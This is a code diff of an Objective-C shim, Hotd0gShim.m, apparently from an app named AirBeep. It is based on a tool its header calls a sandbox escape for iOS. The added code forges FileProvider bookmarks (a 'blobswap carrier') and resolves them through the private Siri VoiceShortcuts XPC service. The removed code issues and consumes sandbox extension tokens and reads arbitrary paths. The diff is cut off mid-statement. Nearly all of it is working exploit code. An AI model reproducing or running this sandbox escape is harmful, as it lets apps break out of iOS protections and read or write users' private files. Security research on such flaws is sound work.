@@ -1,12 +1,13 @@
-
-
-
-
-
-
+//
+//  Hotd0gShim.m
+//  AirBeep
+//
+//  Based on hotd0g by Simon Münch (lostfnm):
+//  https://github.com/lostfnm/hotd0g
+//
 
 /*
-     hotd0g - A sandbox escape for iOS 15.0 - 27.3 (RC).
+     hotd0g - A sandbox escape for iOS 15.0 - 27.4 beta 1.
      Copyright (C) 2026 Simon Münch (lostfnm)
 
      This program is free software: you can redistribute it and/or modify
@@ -24,271 +25,242 @@
 */
 
 #import "Hotd0gShim.h"
-#import <FileProvider/FileProvider.h>
-#import <dlfcn.h>
+#import "bookmark.h"
+
 #import <dirent.h>
-#import <sys/stat.h>
-#import <unistd.h>
+#import <dlfcn.h>
 #import <errno.h>
 #import <fcntl.h>
-#import <sys/utsname.h>
-#import <sys/sysctl.h>
-#import <notify.h>
+#import <libkern/OSByteOrder.h>
+#import <limits.h>
+#import <stdarg.h>
+#import <stdatomic.h>
+#import <stdlib.h>
+#import <string.h>
+#import <sys/mount.h>
+#import <sys/stat.h>
+#import <sys/syscall.h>
+#import <unistd.h>
+
+#ifndef SYS_fsgetpath
+#define SYS_fsgetpath 557
+#endif
 
 extern int64_t sandbox_extension_consume(const char *token);
-extern int sandbox_extension_release(int64_t handle);
-extern const char *sandbox_extension_issue_file(const char *extension_class, const char *path, uint32_t flags);
 
 @class FPSandboxingURLWrapper;
 
-
-
+/// `resolveBookmarkData:completion:` replies with THREE arguments
+/// (wrapper, bookmark, error). Matching the exact signature matters — a bare
+/// `(id)` reply yields a misleading 4097/INTERRUPTED error.
 @protocol HDVoiceShortcuts <NSObject>
 - (void)getVoiceShortcutsWithCompletion:(void (^)(NSArray *shortcuts, NSError *error))completion;
 - (void)resolveBookmarkData:(NSData *)data
                  completion:(void (^)(FPSandboxingURLWrapper *wrapper, NSData *bookmark, NSError *error))completion;
 @end
 
-@protocol HDFileProviderDaemon <NSObject>
-- (void)getDomainsForProviderIdentifier:(NSString *)provider
-                      completionHandler:(void (^)(NSString *providerIdentifier, NSArray *domains, NSError *error))completion;
-- (void)addDomain:(id)domain forProviderIdentifier:(NSString *)provider
-        byImportingDirectoryAtURL:(NSURL *)url nonWrappedURL:(NSURL *)nonWrappedURL
-        userAllowedDBDrop:(BOOL)allowed knownFolders:(NSArray *)knownFolders
-        completionHandler:(void (^)(NSString *domainIdentifier, NSError *error))completion;
-- (void)removeDomain:(id)domain completionHandler:(void (^)(NSError *error))completion;
-- (void)extendSandboxForFileURL:(NSURL *)url fromProviderID:(NSString *)provider
-    toConsumerID:(NSString *)consumer completionHandler:(void (^)(FPSandboxingURLWrapper *wrapper, NSError *error))completion;
-- (void)extendBookmarkForFileURL:(NSURL *)url toConsumerID:(NSString *)consumer
-    options:(NSUInteger)options completionHandler:(void (^)(NSData *bookmark, NSError *error))completion;
-- (void)extendBookmarkForItemID:(id)itemID consumerID:(NSString *)consumer
-    completionHandler:(void (^)(NSString *bookmarkableString, NSError *error))completion;
-- (void)documentURLFromItemID:(id)itemID creatingPlaceholderIfMissing:(BOOL)create
-    ignoreAlternateContentsURL:(BOOL)ignore
-    completionHandler:(void (^)(FPSandboxingURLWrapper *wrapper, FPSandboxingURLWrapper *alternate, NSError *error))completion;
-@end
-
 #pragma mark - logging
 
-static void (^gLog)(NSString *) = nil;
-static id gConn = nil;
-static id<HDVoiceShortcuts> gProxy = nil;
+static HDLogCallback gLog = NULL;
 
-void hd_set_logger(void (^log)(NSString *line)) { gLog = [log copy]; }
-
-static NSData *BMWithoutExtensions(NSData *src);
-
-// If the XPC connection died (or stopped answering), clear it so the next
-// call reconnects instead of waiting out a timeout for every single grant.
-static void DropConnection(void) {
-    gProxy = nil;
-    gConn = nil;
+void hd_set_logger(HDLogCallback log) {
+    gLog = log;
 }
 
-static void L(NSString *fmt, ...) {
-    va_list ap; va_start(ap, fmt);
-    NSString *line = [[NSString alloc] initWithFormat:fmt arguments:ap];
-    va_end(ap);
-    fprintf(stdout, "[hotd0g] %s\n", line.UTF8String ?: "(null)");
-    fflush(stdout);
+static void L(NSString *format, ...) {
+    va_list args;
+    va_start(args, format);
+    NSString *line = [[NSString alloc] initWithFormat:format arguments:args];
+    va_end(args);
     NSLog(@"[hotd0g] %@", line);
-    if (gLog) gLog(line);
+    HDLogCallback log = gLog;
+    const char *message = line.UTF8String;
+    if (log && message) log(NULL, message);
+}
+
+static NSString *ErrnoDetail(int code) {
+    return [NSString stringWithFormat:@"%s (errno %d)", strerror(code), code];
 }
 
 static NSString *NormalizedPrivatePath(NSString *path) {
-    return [path hasPrefix:@"/var/"] ? [@"/private" stringByAppendingString:path] : (path ?: @"");
+    if (!path.length) return @"";
+    return [path hasPrefix:@"/var/"] ? [@"/private" stringByAppendingString:path] : path;
 }
 
-#pragma mark - read-only filesystem primitives
+#pragma mark - blobswap carrier
 
-static NSString *ModeString(mode_t m) {
-    char s[11];
-    switch (m & S_IFMT) {
-        case S_IFDIR:  s[0] = 'd'; break;
-        case S_IFLNK:  s[0] = 'l'; break;
-        case S_IFREG:  s[0] = '-'; break;
-        case S_IFSOCK: s[0] = 's'; break;
-        case S_IFIFO:  s[0] = 'p'; break;
-        case S_IFCHR:  s[0] = 'c'; break;
-        case S_IFBLK:  s[0] = 'b'; break;
-        default:       s[0] = '?'; break;
-    }
-    const char *rwx = "rwxrwxrwx";
-    for (int i = 0; i < 9; i++) s[i + 1] = (m & (1 << (8 - i))) ? rwx[i] : '-';
-    if (m & S_ISUID) s[3] = (m & S_IXUSR) ? 's' : 'S';
-    if (m & S_ISGID) s[6] = (m & S_IXGRP) ? 's' : 'S';
-    if (m & S_ISVTX) s[9] = (m & S_IXOTH) ? 't' : 'T';
-    s[10] = 0;
-    return @(s);
+/// The carrier bookmark the blobswap route forges. It comes from a folder the
+/// user picked under "On My iPhone"; its FileProvider identifier (fpid) is
+/// rewritten for each target and resolved by siriactionsd.
+static NSData *gCarrier = nil;
+
+void hd_set_carrier(NSData *bookmark) {
+    gCarrier = [bookmark copy];
 }
 
-
-static int CountEntries(const char *p) {
-    DIR *d = opendir(p);
-    if (!d) return -1;
-    int n = 0;
-    struct dirent *e;
-    while ((e = readdir(d))) {
-        if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
-        n++;
-    }
-    closedir(d);
-    return n;
+BOOL hd_has_carrier(void) {
+    return gCarrier.length > 0;
 }
 
+#pragma mark - code signature
 
-static NSDictionary *StatusCommon(NSString *path, BOOL count) {
-    const char *p = path.fileSystemRepresentation;
-    if (!p) return @{ @"exists": @NO, @"errnoValue": @(EINVAL), @"isDir": @NO,
-                      @"readable": @NO, @"writable": @NO, @"listable": @NO,
-                      @"entryCount": @(-1) };
-    struct stat st;
-    BOOL exists = (lstat(p, &st) == 0);
-    int le = exists ? 0 : errno;
-    BOOL isDir = NO;
-    if (exists) {
-        isDir = S_ISDIR(st.st_mode);
-        if (S_ISLNK(st.st_mode)) {
-            struct stat ts;
-            if (stat(p, &ts) == 0) isDir = S_ISDIR(ts.st_mode);
+/// Reads the entitlements of the running process and the embedded provisioning
+/// profile. A refused XPC lookup can then be told apart from a signature that
+/// simply lacks `com.apple.developer.siri`, which no amount of retrying fixes.
+NSDictionary *hd_signing_info(void) {
+    NSMutableDictionary *info = [NSMutableDictionary dictionary];
+
+    void *security = dlopen("/System/Library/Frameworks/Security.framework/Security", RTLD_NOW);
+    CFTypeRef (*createFromSelf)(CFAllocatorRef) =
+        security ? (CFTypeRef (*)(CFAllocatorRef))dlsym(security, "SecTaskCreateFromSelf") : NULL;
+    CFTypeRef (*copyValue)(CFTypeRef, CFStringRef, CFTypeRef *) =
+        security ? (CFTypeRef (*)(CFTypeRef, CFStringRef, CFTypeRef *))dlsym(security,
+            "SecTaskCopyValueForEntitlement") : NULL;
+
+    NSString *siri = @"unknown";
+    NSString *team = @"";
+    NSString *appID = @"";
+    if (createFromSelf && copyValue) {
+        CFTypeRef task = createFromSelf(kCFAllocatorDefault);
+        if (task) {
+            CFTypeRef siriValue = copyValue(task, CFSTR("com.apple.developer.siri"), NULL);
+            if (!siriValue) {
+                siri = @"absent";
+            } else {
+                BOOL enabled = YES;
+                if ([(__bridge id)siriValue isKindOfClass:[NSNumber class]])
+                    enabled = [(__bridge id)siriValue boolValue];
+                siri = enabled ? @"present" : @"absent";
+                CFRelease(siriValue);
+            }
+
+            CFTypeRef teamValue = copyValue(task, CFSTR("com.apple.developer.team-identifier"), NULL);
+            if (teamValue) {
+                if ([(__bridge id)teamValue isKindOfClass:[NSString class]])
+                    team = [NSString stringWithString:(__bridge NSString *)teamValue];
+                CFRelease(teamValue);
+            }
+
+            CFTypeRef appValue = copyValue(task, CFSTR("application-identifier"), NULL);
+            if (appValue) {
+                if ([(__bridge id)appValue isKindOfClass:[NSString class]])
+                    appID = [NSString stringWithString:(__bridge NSString *)appValue];
+                CFRelease(appValue);
+            }
+            CFRelease(task);
         }
     }
-    BOOL readable = (access(p, R_OK) == 0);
-    BOOL writable = (access(p, W_OK) == 0);
-    int n = count && isDir ? CountEntries(p) : -1;
-    return @{ @"exists": @(exists), @"errnoValue": @(le), @"isDir": @(isDir),
-              @"readable": @(readable), @"writable": @(writable),
-              @"listable": @(count ? (n >= 0) : (readable && isDir)),
-              @"entryCount": @(n),
-              @"size": @(exists ? (unsigned long long)st.st_size : 0),
-              @"modeString": exists ? ModeString(st.st_mode) : @"?????????",
-              @"uid": @(exists ? st.st_uid : 0),
-              @"gid": @(exists ? st.st_gid : 0),
-              @"mtime": @(exists ? (double)st.st_mtimespec.tv_sec : 0) };
+
+    // The embedded profile is a CMS blob whose plist payload is plain text, so a
+    // byte search is enough to tell whether the profile carries the entitlement.
+    NSString *profilePath = [[[NSBundle mainBundle] bundlePath]
+        stringByAppendingPathComponent:@"embedded.mobileprovision"];
+    NSData *profile = [NSData dataWithContentsOfFile:profilePath];
+    BOOL profileHasSiri = NO;
+    if (profile.length) {
+        NSData *needle = [@"com.apple.developer.siri" dataUsingEncoding:NSUTF8StringEncoding];
+        profileHasSiri = [profile rangeOfData:needle options:0
+                                       range:NSMakeRange(0, profile.length)].location != NSNotFound;
+    }
+
+    // siriactionsd checks the client's application-identifier and refuses a
+    // signature whose app id belongs to another app (NSCocoaErrorDomain 4097 on
+    // the first message). Shared signing profiles are often bound to a different
+    // bundle id, which looks exactly like a permission bug otherwise.
+    NSString *bundleID = [[NSBundle mainBundle] bundleIdentifier] ?: @"";
+    BOOL bundleMismatch = appID.length > 0 && bundleID.length > 0 &&
+        ![appID hasSuffix:[@"." stringByAppendingString:bundleID]];
+
+    info[@"siriEntitlement"] = siri;
+    info[@"teamIdentifier"] = team;
+    info[@"applicationIdentifier"] = appID;
+    info[@"bundleMismatch"] = @(bundleMismatch);
+    info[@"profilePresent"] = @(profile.length > 0);
+    info[@"profileHasSiri"] = @(profileHasSiri);
+    info[@"summary"] = [NSString stringWithFormat:@"siri=%@ team=%@ appid=%@ bundleMatch=%@ profile=%@ siriInProfile=%@",
+        siri, team.length ? team : @"-", appID.length ? appID : @"-",
+        bundleMismatch ? @"NO" : @"yes",
+        profile.length ? @"yes" : @"no", profileHasSiri ? @"yes" : @"no"];
+    return info;
 }
 
-NSDictionary *hd_status(NSString *path) { return StatusCommon(path, YES); }
+#pragma mark - XPC connection state
 
-NSDictionary *hd_list(NSString *path) {
-    const char *p = path.fileSystemRepresentation;
-    DIR *d = p ? opendir(p) : NULL;
-    if (!d) {
-        int e = p ? errno : EINVAL;
-        return @{ @"ok": @NO, @"errnoValue": @(e), @"entries": @[] };
-    }
-    NSMutableArray *out = [NSMutableArray array];
-    struct dirent *e;
-    int readError = 0;
-    NSUInteger skippedNames = 0;
-    for (;;) {
-        errno = 0;
-        e = readdir(d);
-        if (!e) {
-            readError = errno;
-            break;
-        }
-        if (!strcmp(e->d_name, ".") || !strcmp(e->d_name, "..")) continue;
-        NSString *name = @(e->d_name);
-        if (!name) {
-            skippedNames++;
-            continue;
-        }
-        NSString *full = [path isEqualToString:@"/"]
-            ? [@"/" stringByAppendingString:name]
-            : [path stringByAppendingPathComponent:name];
-        const char *fp = full.fileSystemRepresentation;
+static id gConn = nil;
+static id<HDVoiceShortcuts> gProxy = nil;
+static _Atomic(bool) gInterrupted = false;
+static _Atomic(bool) gInvalidated = false;
+static NSString *gLastXPCError = nil;
+static dispatch_semaphore_t gPendingSemaphore = nil;
 
-        struct stat st;
-        BOOL haveStat = (fp && lstat(fp, &st) == 0);
-        BOOL isLink = haveStat && S_ISLNK(st.st_mode);
-        BOOL isDir  = haveStat && S_ISDIR(st.st_mode);
-        NSString *linkTarget = nil;
-        BOOL linkIsDir = NO;
-        if (isLink) {
-            char buf[PATH_MAX];
-            ssize_t n = readlink(fp, buf, sizeof(buf) - 1);
-            if (n > 0) { buf[n] = 0; linkTarget = @(buf); }
-            struct stat ts;
-            if (stat(fp, &ts) == 0) linkIsDir = S_ISDIR(ts.st_mode);
-        }
-        [out addObject:@{
-            @"name": name,
-            @"path": full,
-            @"isDir": @(isDir),
-            @"isLink": @(isLink),
-            @"linkTarget": linkTarget ?: @"",
-            @"linkIsDir": @(linkIsDir),
-            @"size": @(haveStat ? (unsigned long long)st.st_size : 0),
-            @"mode": @(haveStat ? st.st_mode : 0),
-            @"modeString": haveStat ? ModeString(st.st_mode) : @"?????????",
-            @"uid": @(haveStat ? st.st_uid : 0),
-            @"gid": @(haveStat ? st.st_gid : 0),
-            @"mtime": @(haveStat ? (double)st.st_mtimespec.tv_sec : 0),
-            @"readable": @(fp && access(fp, R_OK) == 0),
-            @"writable": @(fp && access(fp, W_OK) == 0),
-            @"statted": @(haveStat),
-        }];
-    }
-    closedir(d);
-    if (readError)
-        return @{ @"ok": @NO, @"complete": @NO, @"errnoValue": @(readError),
-                  @"skippedNames": @(skippedNames), @"entries": out };
-    [out sortUsingComparator:^NSComparisonResult(NSDictionary *a, NSDictionary *b) {
-        BOOL da = [a[@"isDir"] boolValue] || [a[@"linkIsDir"] boolValue];
-        BOOL db = [b[@"isDir"] boolValue] || [b[@"linkIsDir"] boolValue];
-        if (da != db) return da ? NSOrderedAscending : NSOrderedDescending;
-        return [a[@"name"] localizedStandardCompare:b[@"name"]];
-    }];
-    return @{ @"ok": @YES, @"complete": @(skippedNames == 0),
-              @"skippedNames": @(skippedNames), @"errnoValue": @0, @"entries": out };
+static NSLock *ConnectLock(void) {
+    static NSLock *lock;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ lock = [NSLock new]; });
+    return lock;
 }
 
-NSDictionary *hd_read(NSString *path, unsigned long long offset, unsigned long long maxBytes) {
-    const char *p = path.fileSystemRepresentation;
-    int fd = p ? open(p, O_RDONLY) : -1;
-    if (fd < 0) return @{ @"ok": @NO, @"errnoValue": @(p ? errno : EINVAL), @"size": @0 };
-    struct stat st;
-    unsigned long long size = (fstat(fd, &st) == 0) ? (unsigned long long)st.st_size : 0;
-    if (offset && lseek(fd, (off_t)offset, SEEK_SET) < 0) {
-        int e = errno; close(fd);
-        return @{ @"ok": @NO, @"errnoValue": @(e), @"size": @(size) };
-    }
-    NSMutableData *buf = [NSMutableData dataWithLength:(NSUInteger)maxBytes];
-    ssize_t got = read(fd, buf.mutableBytes, (size_t)maxBytes);
-    int e = (got < 0) ? errno : 0;
-    close(fd);
-    if (got < 0) return @{ @"ok": @NO, @"errnoValue": @(e), @"size": @(size) };
-    [buf setLength:(NSUInteger)got];
-    return @{ @"ok": @YES, @"errnoValue": @0, @"size": @(size), @"data": buf };
+static NSLock *ErrorLock(void) {
+    static NSLock *lock;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ lock = [NSLock new]; });
+    return lock;
 }
 
-#pragma mark - the bug
-
-static NSString *TokenPreview(NSData *token) {
-    NSMutableString *s = [NSMutableString string];
-    const unsigned char *b = token.bytes;
-    for (NSUInteger i = 0; i < MIN(token.length, (NSUInteger)320); i++) {
-        if (b[i] >= 0x20 && b[i] < 0x7f) [s appendFormat:@"%c", b[i]];
-        else [s appendFormat:@"\\x%02x", b[i]];
-    }
-    return s;
+static void SetLastXPCError(NSString *error) {
+    NSLock *lock = ErrorLock();
+    [lock lock];
+    gLastXPCError = [error copy];
+    [lock unlock];
 }
 
+static NSString *LastXPCError(void) {
+    NSLock *lock = ErrorLock();
+    [lock lock];
+    NSString *error = gLastXPCError;
+    [lock unlock];
+    return error;
+}
 
+/// The proxy's error handler fires when a call cannot be delivered. Wake the
+/// waiting call immediately instead of letting it sit until the timeout.
+static void BeginPending(dispatch_semaphore_t semaphore) {
+    NSLock *lock = ErrorLock();
+    [lock lock];
+    gPendingSemaphore = semaphore;
+    [lock unlock];
+}
 
-static NSString *TokenClass(NSData *token) {
-    NSString *s = [[NSString alloc] initWithData:token encoding:NSASCIIStringEncoding];
-    if (!s) {
-        NSMutableString *m = [NSMutableString string];
-        const unsigned char *b = token.bytes;
-        for (NSUInteger i = 0; i < token.length; i++)
-            [m appendFormat:@"%c", (b[i] >= 0x20 && b[i] < 0x7f) ? b[i] : '.'];
-        s = m;
+static void EndPending(void) {
+    NSLock *lock = ErrorLock();
+    [lock lock];
+    gPendingSemaphore = nil;
+    [lock unlock];
+}
+
+static void SignalPending(void) {
+    NSLock *lock = ErrorLock();
+    [lock lock];
+    dispatch_semaphore_t semaphore = gPendingSemaphore;
+    gPendingSemaphore = nil;
+    [lock unlock];
+    if (semaphore) dispatch_semaphore_signal(semaphore);
+}
+
+static BOOL ConnectionLost(void) {
+    return atomic_load(&gInterrupted) || atomic_load(&gInvalidated);
+}
+
+static void ResetConnectionLocked(void) {
+    if (gConn) {
+        [gConn setInterruptionHandler:nil];
+        [gConn setInvalidationHandler:nil];
+        [gConn invalidate];
     }
-    if ([s containsString:@"com.apple.app-sandbox.read-write"]) return @"read-write";
-    if ([s containsString:@"com.apple.app-sandbox.read"])       return @"read";
-    if ([s containsString:@"com.apple.security.exception"])      return @"exception";
-    return @"unknown";
+    gConn = nil;
+    gProxy = nil;
+    atomic_store(&gInterrupted, false);
+    atomic_store(&gInvalidated, false);
 }
 
 static void LoadFrameworks(void) {
@@ -300,493 +272,264 @@ static void LoadFrameworks(void) {
         "/System/Library/Frameworks/FileProvider.framework/FileProvider",
     };
     for (int i = 0; i < 5; i++) {
-        void *h = dlopen(paths[i], RTLD_NOW);
-        L(@"dlopen %s -> %s", strrchr(paths[i], '/') + 1, h ? "ok" : dlerror());
+        void *handle = dlopen(paths[i], RTLD_NOW);
+        const char *name = strrchr(paths[i], '/') + 1;
+        if (handle) {
+            L(@"dlopen %s -> ok", name);
+        } else {
+            const char *error = dlerror();
+            L(@"dlopen %s -> %s", name, error ? error : "failed");
+        }
     }
-}
-
-static NSLock *ConnectLock(void) {
-    static NSLock *l;
-    static dispatch_once_t once;
-    dispatch_once(&once, ^{ l = [NSLock new]; });
-    return l;
 }
 
 NSDictionary *hd_connect(void) {
-    setvbuf(stdout, NULL, _IONBF, 0);
     NSLock *lock = ConnectLock();
     [lock lock];
 
+    // A connection that was interrupted or invalidated cannot be reused.
+    if (ConnectionLost()) {
+        ResetConnectionLocked();
+    }
     if (gProxy && gConn) {
         [lock unlock];
-        L(@"hd_connect: reusing the live connection");
-        return @{ @"ok": @YES, @"protocolReal": @(NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface") != nil),
-                  @"control": @"reused", @"shortcutCount": @(-1) };
+        return @{ @"ok": @YES, @"stage": @"done", @"detail": @"reused the live connection" };
     }
+
     LoadFrameworks();
 
-    // Try waking up/notifying Siri Shortcuts daemon before connecting
-    notify_post("com.apple.siri.VoiceShortcuts.launch");
-    notify_post("com.apple.sintents.ready");
-    usleep(200000); // 200ms grace period
+    NSDictionary *signing = hd_signing_info();
+    L(@"signing: %@", signing[@"summary"]);
 
-    Class connCls = NSClassFromString(@"NSXPCConnection");
-    if (!connCls) { [lock unlock]; return @{ @"ok": @NO, @"error": @"NSXPCConnection absent" }; }
-
-    // Attempt connection with retry logic (up to 3 attempts)
-    for (int attempt = 1; attempt <= 3; attempt++) {
-        gConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
-                                      withObject:@"com.apple.siri.VoiceShortcuts.xpc"
-                                      withObject:@(4096)]; // NSXPCConnectionPrivileged / options
-        if (!gConn) {
-            gConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
-                                          withObject:@"com.apple.siri.VoiceShortcuts.xpc"
-                                          withObject:nil];
-        }
-        if (gConn) break;
-        usleep(400000); // 400ms between attempts
-    }
-
-    if (!gConn) { [lock unlock]; return @{ @"ok": @NO, @"error": @"could not create NSXPCConnection after retries" }; }
-
-    Protocol *real = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
-    NSXPCInterface *iface = real
-        ? [NSXPCInterface interfaceWithProtocol:real]
-        : [NSXPCInterface interfaceWithProtocol:@protocol(HDVoiceShortcuts)];
-    L(real ? @"interface built from REAL VCVoiceShortcutManagerXPCInterface"
-           : @"WARNING: real protocol absent, using local declaration");
-    [gConn setRemoteObjectInterface:iface];
-    [gConn setInterruptionHandler:^{ L(@"!! INTERRUPTED"); }];
-    [gConn setInvalidationHandler:^{ L(@"!! INVALIDATED"); }];
-    [gConn resume];
-    L(@"xpc_connect com.apple.siri.VoiceShortcuts.xpc -> resumed");
-
-    gProxy = [gConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
-        L(@"proxy error: %@ %ld %@", e.domain, (long)e.code, e.localizedDescription);
-        DropConnection();
-    }];
-
-
-    __block NSNumber *count = nil;
-    __block NSString *cerr = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    [gProxy getVoiceShortcutsWithCompletion:^(NSArray *shortcuts, NSError *error) {
-        if (shortcuts) count = @(shortcuts.count);
-        if (error) cerr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
-        dispatch_semaphore_signal(sem);
-    }];
-    BOOL timedOut = dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 3 * NSEC_PER_SEC)) != 0;
-    if (timedOut || cerr != nil) {
-        L(@"CONTROL getVoiceShortcuts -> Tier 1 failed, trying Tier 2 (FileProviderDaemon)");
-        DropConnection();
-        // Tier 2: Connect to FileProviderDaemon
-        @try {
-            Class connCls = NSClassFromString(@"NSXPCConnection");
-            if (connCls) {
-                gConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
-                                              withObject:@"com.apple.FileProvider"
-                                              withObject:@(4096)];
-                if (!gConn) {
-                    gConn = [[connCls alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
-                                                  withObject:@"com.apple.fileproviderd"
-                                                  withObject:@(4096)];
-                }
-                if (gConn) {
-                    NSXPCInterface *fpIface = [NSXPCInterface interfaceWithProtocol:@protocol(HDFileProviderDaemon)];
-                    [gConn setRemoteObjectInterface:fpIface];
-                    [gConn resume];
-                    gProxy = [gConn remoteObjectProxyWithErrorHandler:^(NSError *e) {
-                        L(@"Tier 2 proxy error: %@", e);
-                    }];
-                    L(@"Tier 2 (FileProviderDaemon) connected successfully");
-                    [lock unlock];
-                    return @{ @"ok": @YES, @"protocolReal": @NO, @"control": @"Tier2-FileProviderDaemon", @"shortcutCount": @(-1) };
-                }
-            }
-        } @catch (NSException *ex) {
-            L(@"Tier 2 exception: %@", ex.reason);
-        }
-
-        // Tier 3: Direct local client C-SPI / Sandbox Extension fallback
-        L(@"Tier 3 activated: using direct sandbox extension fallback");
+    Class connectionClass = NSClassFromString(@"NSXPCConnection");
+    if (!connectionClass) {
         [lock unlock];
-        return @{ @"ok": @YES, @"protocolReal": @NO, @"control": @"Tier3-DirectSPI", @"shortcutCount": @(-1) };
-    }
-    L(@"CONTROL getVoiceShortcuts -> count=%@ error=%@", count ?: @"nil", cerr ?: @"none");
-    [lock unlock];
-    return @{ @"ok": @YES, @"protocolReal": @(real != nil),
-              @"control": count ? [NSString stringWithFormat:@"%@ shortcuts", count] : (cerr ?: @"replied"),
-              @"shortcutCount": count ?: @(-1) };
-}
-
-NSDictionary *hd_grant(NSString *path) {
-    if (!gProxy) {
-        NSDictionary *c = hd_connect();
-        if (![c[@"ok"] boolValue])
-            return @{ @"ok": @NO, @"stage": @"connect", @"tokenClass": @"none",
-                      @"tokenBytes": @0, @"handle": @(-1),
-                      @"error": c[@"error"] ?: @"connect failed" };
+        return @{ @"ok": @NO, @"stage": @"connect", @"detail": @"NSXPCConnection is unavailable" };
     }
 
-    NSDictionary *before = hd_status(path);
-    L(@"grant %@", path);
-    L(@"  BEFORE exists=%@ readable=%@ writable=%@ listable=%@ entries=%@ errno=%@",
-      before[@"exists"], before[@"readable"], before[@"writable"],
-      before[@"listable"], before[@"entryCount"], before[@"errnoValue"]);
-
-
-
-
-    if (![before[@"exists"] boolValue]) {
-        L(@"  cannot lstat (errno=%@) -> UNTESTED, bookmark cannot be built", before[@"errnoValue"]);
-        return @{ @"ok": @NO, @"stage": @"lstat", @"tokenClass": @"none",
-                  @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
-                  @"error": [NSString stringWithFormat:@"lstat failed, errno=%@ — UNTESTED, not denied",
-                             before[@"errnoValue"]] };
+    id connection = nil;
+#pragma clang diagnostic push
+#pragma clang diagnostic ignored "-Warc-performSelector-leaks"
+    connection = [[connectionClass alloc] performSelector:NSSelectorFromString(@"initWithMachServiceName:options:")
+                                              withObject:@"com.apple.siri.VoiceShortcuts.xpc"
+                                              withObject:nil];
+#pragma clang diagnostic pop
+    if (!connection) {
+        [lock unlock];
+        return @{ @"ok": @NO, @"stage": @"connect", @"detail": @"could not create the XPC connection" };
     }
+    gConn = connection;
 
-    NSError *bmErr = nil;
-    NSURL *target = [NSURL fileURLWithPath:path];
-    NSData *bm = [target bookmarkDataWithOptions:0 includingResourceValuesForKeys:nil
-                                   relativeToURL:nil error:&bmErr];
-    if (!bm.length) {
-        L(@"  bookmarkDataWithOptions failed: %@ %ld", bmErr.domain, (long)bmErr.code);
-        return @{ @"ok": @NO, @"stage": @"bookmark", @"tokenClass": @"none",
-                  @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
-                  @"error": [NSString stringWithFormat:@"%@ %ld — UNTESTED, not denied",
-                             bmErr.domain, (long)bmErr.code] };
-    }
-    L(@"  bookmark built: %lu B", (unsigned long)bm.length);
+    // Build the interface from the daemon's real protocol so the wire signature
+    // cannot be ours to get wrong; fall back to the local declaration only when
+    // the framework did not load.
+    Protocol *realProtocol = NSProtocolFromString(@"VCVoiceShortcutManagerXPCInterface");
+    NSXPCInterface *interface = realProtocol
+        ? [NSXPCInterface interfaceWithProtocol:realProtocol]
+        : [NSXPCInterface interfaceWithProtocol:@protocol(HDVoiceShortcuts)];
+    L(realProtocol ? @"interface: real VCVoiceShortcutManagerXPCInterface"
+                   : @"WARNING: real protocol absent, using the local declaration");
 
-    __block NSData *scope = nil;
-    __block NSString *resolved = nil;
-    __block NSString *xerr = nil;
-    __block NSString *wrapperClass = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    
-    // Check if we are using Tier 3 (Direct SPI) or active proxy
-    NSString *controlStatus = @"proxy";
-    if (gProxy && gConn) {
-        controlStatus = @"fileprovider";
-    }
-
-    void (^resolutionBlock)(FPSandboxingURLWrapper *w, NSData *bookmark, NSError *error) = ^(FPSandboxingURLWrapper *w, NSData *bookmark, NSError *error) {
-        id wo = (id)w;
-        if (wo) {
-            wrapperClass = NSStringFromClass([wo class]);
-            @try {
-                scope = [wo valueForKey:@"scope"];
-                resolved = [[wo valueForKey:@"url"] path];
-            } @catch (NSException *ex) {
-                xerr = [NSString stringWithFormat:@"KVC on wrapper: %@", ex.reason];
-            }
-        }
-        if (error) xerr = [NSString stringWithFormat:@"%@ %ld", error.domain, (long)error.code];
-        dispatch_semaphore_signal(sem);
-    };
-
-    @try {
-        if ([controlStatus isEqualToString:@"fileprovider"] && [gProxy conformsToProtocol:@protocol(HDFileProviderDaemon)]) {
-            [(id<HDFileProviderDaemon>)gProxy extendBookmarkForFileURL:target toConsumerID:nil options:0 completionHandler:^(NSData *extData, NSError *err) {
-                if (extData) { scope = extData; resolved = path; }
-                if (err) xerr = [NSString stringWithFormat:@"FP error: %@", err.localizedDescription];
-                dispatch_semaphore_signal(sem);
-            }];
-        } else if (gProxy) {
-            [gProxy resolveBookmarkData:BMWithoutExtensions(bm) completion:resolutionBlock];
-        } else {
-            // Tier 3 Direct Sandbox Extension issue fallback
-            const char *ext = sandbox_extension_issue_file("com.apple.app-sandbox.read-write", path.UTF8String, 0);
-            if (ext) {
-                scope = [NSData dataWithBytes:ext length:strlen(ext)];
-                resolved = path;
-            } else {
-                xerr = @"Direct sandbox_extension_issue_file failed";
-            }
-            dispatch_semaphore_signal(sem);
-        }
-    } @catch (NSException *ex) {
-        xerr = [NSString stringWithFormat:@"Resolution exception: %@", ex.reason];
-        dispatch_semaphore_signal(sem);
-    }
-    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8 * NSEC_PER_SEC)) != 0) {
-        L(@"  resolveBookmarkData -> NO REPLY within 8s");
-        DropConnection();
-        return @{ @"ok": @NO, @"stage": @"timeout", @"tokenClass": @"none",
-                  @"tokenBytes": @0, @"handle": @(-1), @"before": before, @"after": before,
-                  @"error": @"no reply within 8s" };
-    }
-    L(@"  resolveBookmarkData -> wrapper=%@ url=%@ scope=%luB error=%@",
-      wrapperClass ?: @"nil", resolved ?: @"nil", (unsigned long)scope.length, xerr ?: @"none");
-
-    if (!scope.length) {
-
-        return @{ @"ok": @NO, @"stage": @"no-token", @"tokenClass": @"none",
-                  @"tokenBytes": @0, @"handle": @(-1), @"before": before,
